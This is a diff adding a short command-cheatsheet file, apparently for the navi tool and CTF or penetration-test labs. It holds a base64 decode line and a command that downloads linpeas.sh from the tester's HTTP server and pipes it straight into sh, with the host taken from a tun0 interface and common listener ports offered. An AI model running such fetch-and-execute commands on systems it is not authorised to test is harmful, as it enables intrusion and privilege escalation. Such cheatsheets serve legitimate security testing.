@@ -1,0 +1,11 @@
+% utils
+
+# base64 decode a blob
+echo '<blob>' | base64 -d
+
+# Spawn linpeas straight from your HTTP server
+curl -s http://<lhost>:<lport>/linpeas.sh | sh
+
+# Variable value sources -----------------------------------------------------
+$ lhost: ip -4 -o addr show tun0 2>/dev/null | awk '{print $4}' | cut -d/ -f1
+$ lport: printf '4444\n443\n80\n8000\n9001\n1337\n'
